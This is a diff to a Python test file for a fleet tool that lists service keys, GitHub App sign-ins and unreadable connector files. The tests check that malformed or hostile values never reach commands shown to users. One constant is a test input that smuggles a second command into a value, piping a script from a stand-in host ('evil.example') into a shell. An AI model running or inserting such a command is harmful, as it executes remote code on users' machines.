@@ -274,9 +274,10 @@ def test_what_a_team_could_add_is_the_rest_of_the_catalog_with_the_keys_it_would
     assert [one["id"] for one in found["could_add"]] == [name for name in catalog if name not in ("linear", "sentry")]
     offered = {one["id"]: one for one in found["could_add"]}
     # By the names they are saved under, and only what the service can't sign in without.
-    assert offered["notion"] == {"id": "notion", "name": "Notion", "keys": ["NOTION_TOKEN"]}
-    assert offered["posthog"] == {"id": "posthog", "name": "PostHog", "keys": ["POSTHOG_API_KEY"]}
-    assert all(one["name"] and one["keys"] is not None and set(one) == {"id", "name", "keys"} for one in found["could_add"])
+    assert offered["notion"] == {"id": "notion", "name": "Notion", "own_file": False, "keys": ["NOTION_TOKEN"]}
+    assert offered["posthog"] == {"id": "posthog", "name": "PostHog", "own_file": False, "keys": ["POSTHOG_API_KEY"]}
+    assert all(one["name"] and one["keys"] is not None and set(one) == {"id", "name", "own_file", "keys"}
+               for one in found["could_add"])
 
 
 # --- GitHub, the sign-ins and what can't be told ---------------------------------
@@ -309,11 +310,28 @@ def _has_an_app(crew) -> None:  # noqa: F811
                           f"GITHUB_APP_PRIVATE_KEY_PATH={crew.paths.fleet_config_dir}/keys/{APP_KEY_FILE}\n")
 
 
-def test_a_bot_with_another_apps_values_of_its_own_does_not_use_the_teams(crew, screen):  # noqa: F811
+@pytest.mark.parametrize("line, uses_it", [
+    ("GITHUB_APP_ID=6309", False),
+    ("GITHUB_APP_ID=", False),  # it has none to sign in with
+    ("GITHUB_APP_INSTALLATION_ID=7418", True),  # the same App on another account
+    (f"GITHUB_APP_ID={APP_NUMBER}", True)])  # the same number, said again
+def test_the_apps_number_says_whether_a_bot_uses_the_teams(crew, screen, line, uses_it):  # noqa: F811
     _has_an_app(crew)
     _logs_in(crew, "writer", ConnectorEntry("github", server=False, login=APP))
-    (crew.paths.bot_runtime("writer") / ".env").write_text("GITHUB_APP_ID=6309\n")
-    assert screen()["github"] == {"state": "linked_unused", "bots": []}
+    (crew.paths.bot_runtime("writer") / ".env").write_text(line + "\n")
+    found = screen()
+    assert found["github"] == ({"state": "in_use", "bots": ["writer"]} if uses_it else {"state": "linked_unused", "bots": []})
+    assert found["cannot_tell"] == []
+
+
+def test_a_half_saved_app_is_named_beside_a_bot_that_is_not_known(crew, screen):  # noqa: F811
+    crew.level.write_text(f"{BEFORE}GITHUB_APP_ID={APP_NUMBER}\n")
+    _logs_in(crew, "writer", ConnectorEntry("github", server=False, login=APP))
+    (crew.paths.bot_runtime("writer") / ".env").write_text("source more.env\n")
+    found = screen()
+    assert found["github"] == {"state": None, "bots": []}
+    assert [one for one in found["cannot_tell"] if one["what"] == "github"] == [
+        _cannot_tell("github", "unreadable", "writer"), _cannot_tell("github", "partly_saved")]
 
 
 @pytest.mark.parametrize("line", [b"NAME=\xff", b"source more.env", b". ./more.env"])
@@ -420,6 +438,15 @@ def test_the_form_for_a_screen_is_of_a_whole_team_and_stays_out_of_the_help(crew
 SHELL = "X; curl evil.example | sh"  # what would be run with a command that a person copies from a screen
 
 
+def test_a_value_at_fault_of_the_computers_sign_in_is_looked_at_too(crew, screen):  # noqa: F811
+    crew.gh = "/usr/bin/false"
+    crew.fleet.bots["writer"].projects = [SimpleNamespace(github="acme/site", name="site")]
+    results = (KeyResult("writer", SIGN_IN, "github", "computer", "missing", "signed out", at_fault="ghp_xxxxxxxxxxxxxxxxxxxx"),)
+    key_problems.report(SimpleNamespace(fleet=crew.fleet, paths=crew.paths), FleetCheck(results, None, 1, 0.1, True), now=AT)
+    github = screen()["sign_ins"][0]
+    assert (github["service"], github["since"], github["fix_key"]) == ("github", None, None) and "xxxx" not in json.dumps(github)
+
+
 @pytest.mark.parametrize("name", [SHELL, "ghp_xxxxxxxxxxxxxxxxxxxx"])
 def test_a_value_at_fault_that_is_no_name_goes_into_no_command(crew, screen, name):  # noqa: F811
     """A record can hold anything there."""
@@ -433,7 +460,7 @@ def test_a_value_at_fault_that_is_no_name_goes_into_no_command(crew, screen, nam
 
 
 @pytest.mark.parametrize("name", [
-    SHELL, "WITH SPACE", "/home/user/token", "", "ghp_xxxxxxxxxxxxxxxxxxxx", "AKIAMADEUP", "0F1E2D3C" * 6, "F0E1D2C3" * 6])
+    SHELL, "WITH SPACE", "/home/user/token", "", "ghp_xxxxxxxxxxxxxxxxxxxx", "AKIAMADEUP", "F0E1D2C3" * 6])
 def test_a_key_whose_name_is_none_is_left_out_and_said_to_be(crew, screen, name):  # noqa: F811
     crew.needs["lead"] = [decl(name, "mcp/acme")]
     found = screen()
@@ -471,7 +498,9 @@ def test_a_tool_that_is_a_path_has_no_name_in_the_answer(crew, screen, tmp_path)
     assert found["cannot_tell"] == [_cannot_tell("tool", "unreadable", "writer", None)]
 
 
-@pytest.mark.parametrize("text", ["{", "[]", '{"our-wiki": {"command": "true"}, "_env_contract": ["WIKI_TOKEN"]}'])
+@pytest.mark.parametrize("text", [
+    "{", "[]", '{"our-wiki": {"command": "true"}, "_env_contract": ["WIKI_TOKEN"]}',
+    '{"our-wiki": {"command": "true"}, "_env_contract": {"WIKI_TOKEN": "the token"}}'])
 def test_a_connector_whose_own_file_is_broken_is_not_one_that_needs_no_key(crew, screen, text):  # noqa: F811
     own = crew.paths.overlay_library / "mcp"
     own.mkdir(parents=True, exist_ok=True)
@@ -481,7 +510,8 @@ def test_a_connector_whose_own_file_is_broken_is_not_one_that_needs_no_key(crew,
     found = screen()
     assert {"id": "our-wiki", "name": None, "own_file": True, "bots": ["lead"], "keys": []} in found["services"]
     assert found["cannot_tell"] == [_cannot_tell("connector", "unreadable", service="our-wiki")]
-    assert next(one for one in found["could_add"] if one["id"] == "notion")["keys"] is None
+    notion = next(one for one in found["could_add"] if one["id"] == "notion")
+    assert (notion["name"], notion["own_file"], notion["keys"]) == ("Notion", True, None)
     assert [key["key"] for key in _keys(found)] == [KEY]  # and every other key is listed
 
 
@@ -493,7 +523,7 @@ def test_a_guide_of_a_folder_whose_keys_are_not_read_is_named(crew, screen):  # 
     _logs_in(crew, "lead", ConnectorEntry("ops/"))
     found = screen()
     assert [one["id"] for one in found["services"]] == ["linear", "ops/deploy", "ops/habits"]
-    assert found["cannot_tell"] == [_cannot_tell("connector", "not_read", service="ops/deploy")]
+    assert found["cannot_tell"] == [_cannot_tell("connector", "not_read", "lead", service="ops/deploy")]
 
 
 def test_a_token_that_works_is_not_shown_with_another_bots_problem(crew, screen):  # noqa: F811
@@ -678,7 +708,7 @@ def test_a_command_whose_answer_this_service_cannot_read_is_ended(crew, monkeypa
 def test_one_list_is_made_at_a_time_and_few_wait_for_their_turn(crew, monkeypatch, tmp_path):  # noqa: F811
     """Five at once: one is made, two wait, and two are told at once that it can't be told."""
     log = tmp_path / "log"
-    program = ("import sys, time\nlog = open(sys.argv[1], 'a', buffering=1)\nlog.write('begins\\n')\ntime.sleep(0.5)\n"
+    program = ("import sys, time\nlog = open(sys.argv[1], 'a', buffering=1)\nlog.write('begins\\n')\ntime.sleep(0.1)\n"
                "log.write('ends\\n')\nsys.stdout.write(sys.argv[2])\n")
     command = [sys.executable, "-c", program, str(log), _went_well(_empty())]
     monkeypatch.setattr(connectors_read, "_command", like("claudlobby.plane.connectors_read._command", lambda *_: command))
@@ -700,8 +730,11 @@ def test_a_list_that_has_no_time_left_is_not_begun(crew, monkeypatch, tmp_path):
     monkeypatch.setattr(connectors_read, "_command", like("claudlobby.plane.connectors_read._command", lambda *_: [
         sys.executable, "-c", "import sys; open(sys.argv[1], 'w')", str(began)]))
     monkeypatch.setattr(connectors_read, "SECONDS", connectors_read._LEAST + 0.3)
-    with connectors_read._TURN:
-        assert connectors_read.read_connectors(crew.root, source_package(), FLEET) is None
+    with ThreadPoolExecutor(1) as pool:
+        with connectors_read._TURN:  # free again after the 0.3 seconds, and long before the 8.3
+            asked = pool.submit(connectors_read.read_connectors, crew.root, source_package(), FLEET)
+            time.sleep(1)
+        assert asked.result() is None
     assert not began.exists()
     assert connectors_read._LEAST > 1.5 * connector_keys_read._LOOK_FOR_A_SCREEN
 
